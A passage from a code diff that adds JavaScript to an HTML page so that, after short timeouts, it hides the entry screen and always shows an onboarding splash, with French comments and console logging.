+        if(sce)sce.classList.remove('on');
+        show('ob1');
+      }
+    }
+  },300);
+  /* AUTO-LAUNCH au boot : remplacer l'écran entry par le splash onboarding */
+  setTimeout(function(){
+    try{
+      var seen=localStorage.getItem('lw-onboarding-seen');
+      {/*always*/var sce=document.getElementById('sc-entry');
+        if(sce)sce.classList.remove('on');
+        show('ob1');
+        console.log('[ob] autolaunched ob1');
+      }
+    }catch(e){console.log('[ob] autolaunch error',e.message)}
+  },400);
+})();
+</script>
+</body>
+</html>
